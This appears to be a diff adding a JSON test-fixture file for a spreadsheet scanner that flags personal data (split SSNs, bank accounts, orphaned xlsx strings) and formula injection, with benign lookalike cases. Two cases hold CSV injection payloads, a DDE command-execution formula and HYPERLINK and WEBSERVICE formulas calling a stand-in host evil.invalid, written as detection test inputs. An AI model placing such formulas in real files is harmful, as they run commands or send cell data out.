@@ -1,0 +1,219 @@
+[
+  {
+    "id": "TC01_split_column_ssn",
+    "kind": "tricky",
+    "format": "csv",
+    "headers": ["Employee_ID", "SSN_Part1", "SSN_Part2", "SSN_Part3", "Dept"],
+    "rows": [
+      ["E-101", "246", "81", "3579", "Operations"],
+      ["E-102", "518", "24", "7731", "Accounting"]
+    ],
+    "expectedFindings": [
+      { "ruleId": "ssn_split_columns", "cells": ["B2", "C2", "D2"], "columns": ["SSN_Part1", "SSN_Part2", "SSN_Part3"] },
+      { "ruleId": "ssn_split_columns", "cells": ["B3", "C3", "D3"], "columns": ["SSN_Part1", "SSN_Part2", "SSN_Part3"] }
+    ],
+    "mustNotFlag": ["account_number", "phone", "formula_injection"]
+  },
+  {
+    "id": "TC02_scientific_notation_pii",
+    "kind": "tricky",
+    "format": "xlsx",
+    "headers": ["Client_Code", "Bank_Account", "Employee_SSN", "Status"],
+    "rows": [
+      ["CL-09", "1.23457E+11", "2.46814E+08", "Active"]
+    ],
+    "expectedFindings": [
+      { "ruleId": "account_number", "cells": ["B2"], "columns": ["Bank_Account"], "warningCode": "SCIENTIFIC_NOTATION_PRECISION_LOSS" },
+      { "ruleId": "ssn", "cells": ["C2"], "columns": ["Employee_SSN"], "warningCode": "SCIENTIFIC_NOTATION_PRECISION_LOSS" }
+    ],
+    "mustNotFlag": ["formula_injection", "ein", "dob"]
+  },
+  {
+    "id": "TC03_leading_zero_stripped",
+    "kind": "tricky",
+    "format": "xlsx",
+    "headers": ["Employee_SSN", "Routing_Number", "Home_Zip", "State"],
+    "rows": [
+      ["12345678", "21000021", "2134", "MA"]
+    ],
+    "expectedFindings": [
+      { "ruleId": "ssn", "cells": ["A2"], "columns": ["Employee_SSN"], "warningCode": "LEADING_ZERO_STRIPPED_SSN" },
+      { "ruleId": "routing_number", "cells": ["B2"], "columns": ["Routing_Number"], "warningCode": "LEADING_ZERO_STRIPPED_ABA" },
+      { "ruleId": "home_address", "cells": ["C2"], "columns": ["Home_Zip"], "warningCode": "LEADING_ZERO_STRIPPED_ZIP" }
+    ],
+    "mustNotFlag": ["formula_injection", "ein", "dob"]
+  },
+  {
+    "id": "TC04_formula_dde_and_hyperlink",
+    "kind": "tricky",
+    "format": "csv",
+    "headers": ["Vendor", "Memo", "Attachment_Link", "Feed"],
+    "rows": [
+      [
+        "Acme Supply",
+        "=CMD|' /C calc'!A0",
+        "=HYPERLINK(\"http://evil.invalid/?s=\"&A2,\"View Invoice\")",
+        "=WEBSERVICE(\"http://evil.invalid/ping\")"
+      ]
+    ],
+    "expectedFindings": [
+      { "ruleId": "formula_injection", "cells": ["B2", "C2", "D2"], "columns": ["Memo", "Attachment_Link", "Feed"] },
+      { "ruleId": "formula_dde_function", "cells": ["B2", "C2", "D2"], "columns": ["Memo", "Attachment_Link", "Feed"] }
+    ],
+    "mustNotFlag": ["ssn", "ein", "email"]
+  },
+  {
+    "id": "TC05_formula_prefix_variants",
+    "kind": "tricky",
+    "format": "csv",
+    "headers": ["Note_Tab", "Note_Plus", "Note_MinusExpr", "Note_At", "Note_CR"],
+    "rows": [
+      ["\t=1+1", "+SUM(A1:A5)", "-2+3", "@SUM(1+1)*cmd|' /C calc'!A0", "\r=2+2"]
+    ],
+    "expectedFindings": [
+      { "ruleId": "formula_injection", "cells": ["A2", "B2", "C2", "D2", "E2"], "columns": ["Note_Tab", "Note_Plus", "Note_MinusExpr", "Note_At", "Note_CR"] },
+      { "ruleId": "formula_dde_function", "cells": ["D2"], "columns": ["Note_At"] }
+    ],
+    "mustNotFlag": ["ssn", "phone", "account_number"]
+  },
+  {
+    "id": "TC06_quoted_multiline_csv_with_ssn",
+    "kind": "tricky",
+    "format": "csv",
+    "headers": ["Ticket_ID", "Category", "Notes"],
+    "rows": [
+      [
+        "TK-402",
+        "Onboarding",
+        "Moved to 412 Oak St, Apt 4B\nVerify SSN 314-15-9265, send W-2 to j.doe@example.org"
+      ]
+    ],
+    "expectedFindings": [
+      { "ruleId": "ssn", "cells": ["C2"], "columns": ["Notes"] },
+      { "ruleId": "email", "cells": ["C2"], "columns": ["Notes"] }
+    ],
+    "mustNotFlag": ["formula_injection", "ein", "routing_number"]
+  },
+  {
+    "id": "TC07_xlsx_shared_strings_orphan_and_ghosts",
+    "kind": "tricky",
+    "format": "xlsx",
+    "headers": ["Dept", "Cleared_Cell", "Total"],
+    "rows": [
+      ["Payroll", "", "4820.00"]
+    ],
+    "xlsxArtifacts": {
+      "sharedStringsOrphans": ["412-55-8891", "sarah.payroll@example.org"],
+      "hiddenPartsPresent": [
+        "xl/comments1.xml",
+        "docProps/core.xml",
+        "docProps/app.xml",
+        "xl/calcChain.xml"
+      ]
+    },
+    "expectedFindings": [
+      { "ruleId": "xlsx_shared_strings_orphan", "cells": [], "columns": [], "archivePart": "xl/sharedStrings.xml#orphans" },
+      { "ruleId": "xlsx_comments", "cells": [], "columns": [], "archivePart": "xl/comments1.xml" },
+      { "ruleId": "xlsx_doc_props", "cells": [], "columns": [], "archivePart": "docProps/core.xml" },
+      { "ruleId": "xlsx_doc_props", "cells": [], "columns": [], "archivePart": "docProps/app.xml" },
+      { "ruleId": "xlsx_calc_chain", "cells": [], "columns": [], "archivePart": "xl/calcChain.xml" }
+    ],
+    "mustNotFlag": ["formula_injection", "wages_bonus"]
+  },
+  {
+    "id": "TC08_header_spoofing_tax_vs_order",
+    "kind": "tricky",
+    "format": "csv",
+    "headers": ["Order ID", "Tax ID", "Reference_Note"],
+    "rows": [
+      ["ORD-2026-8841", "45-3829104", "Verify 518-24-7731"],
+      ["ORD-2026-8842", "246-81-3579", "Approved"]
+    ],
+    "expectedFindings": [
+      { "ruleId": "ein", "cells": ["B2"], "columns": ["Tax ID"] },
+      { "ruleId": "ssn", "cells": ["C2", "B3"], "columns": ["Reference_Note", "Tax ID"] }
+    ],
+    "mustNotFlag": ["account_number", "phone", "formula_injection"]
+  },
+  {
+    "id": "TC09_payroll_wages_and_mixed_pii",
+    "kind": "tricky",
+    "format": "xlsx",
+    "headers": ["Employee_Name", "DOB", "Home_Address", "Phone", "Routing_Number", "Bank_Account", "Gross_Wages", "Bonus"],
+    "rows": [
+      ["Jordan Alvarez", "1984-07-19", "742 Pine Ave Apt 3", "(970) 555-0148", "021000021", "9844120073", "$6,450.00", "$1,200.00"]
+    ],
+    "expectedFindings": [
+      { "ruleId": "employee_name", "cells": ["A2"], "columns": ["Employee_Name"] },
+      { "ruleId": "dob", "cells": ["B2"], "columns": ["DOB"] },
+      { "ruleId": "home_address", "cells": ["C2"], "columns": ["Home_Address"] },
+      { "ruleId": "phone", "cells": ["D2"], "columns": ["Phone"] },
+      { "ruleId": "routing_number", "cells": ["E2"], "columns": ["Routing_Number"] },
+      { "ruleId": "account_number", "cells": ["F2"], "columns": ["Bank_Account"] },
+      { "ruleId": "wages_bonus", "cells": ["G2", "H2"], "columns": ["Gross_Wages", "Bonus"], "defaultAction": "keep" }
+    ],
+    "mustNotFlag": ["formula_injection", "ein", "ssn"]
+  },
+  {
+    "id": "TC10_negative_currency_amounts",
+    "kind": "benign",
+    "format": "csv",
+    "headers": ["Entry_No", "Description", "Net_Adjustment", "Variance"],
+    "rows": [
+      ["JE-01", "Vendor credit memo", "-$450.25", "($450.25)"],
+      ["JE-02", "Freight rebate", "-1200.00", "-$12,345.67"]
+    ],
+    "expectedFindings": [],
+    "mustNotFlag": ["formula_injection", "formula_dde_function", "ssn", "account_number", "phone"]
+  },
+  {
+    "id": "TC11_invoice_ids",
+    "kind": "benign",
+    "format": "csv",
+    "headers": ["Invoice_ID", "Vendor_Code", "Terms", "Total"],
+    "rows": [
+      ["INV-2026-0042", "VND-108", "Net 30", "$1,840.00"],
+      ["INV-2026-0199", "VND-214", "Net 15", "$625.50"]
+    ],
+    "expectedFindings": [],
+    "mustNotFlag": ["ssn", "ein", "account_number", "routing_number", "phone", "dob"]
+  },
+  {
+    "id": "TC12_product_skus_9digit_check",
+    "kind": "benign",
+    "format": "csv",
+    "headers": ["Product_SKU", "Item_Name", "Unit_Price", "Qty"],
+    "rows": [
+      ["123-45-6789", "Copper Elbow 3/4in", "$4.25", "120"],
+      ["900-45-6789", "Brass Valve 1in", "$18.50", "40"],
+      ["666-12-3456", "PVC Coupling 2in", "$2.10", "250"]
+    ],
+    "expectedFindings": [],
+    "mustNotFlag": ["ssn", "ein", "phone", "routing_number", "account_number"]
+  },
+  {
+    "id": "TC13_gl_account_codes",
+    "kind": "benign",
+    "format": "xlsx",
+    "headers": ["GL_Account", "Account_Name", "Debit", "Credit"],
+    "rows": [
+      ["4000-01", "Service Revenue", "0.00", "14500.00"],
+      ["5120-04", "Parts & Materials", "3210.40", "0.00"],
+      ["1010-00", "Operating Cash", "11289.60", "0.00"]
+    ],
+    "expectedFindings": [],
+    "mustNotFlag": ["account_number", "routing_number", "ein", "ssn", "phone"]
+  },
+  {
+    "id": "TC14_ordinary_transaction_dates",
+    "kind": "benign",
+    "format": "csv",
+    "headers": ["Batch_ID", "Posting_Date", "Invoice_Date", "Due_Date"],
+    "rows": [
+      ["B-2026-12", "2026-12-26", "12/26/2026", "2027-01-25"],
+      ["B-2026-11", "2026-11-30", "11/15/2026", "2026-12-15"]
+    ],
+    "expectedFindings": [],
+    "mustNotFlag": ["dob", "ssn", "phone", "formula_injection"]
+  }
+]
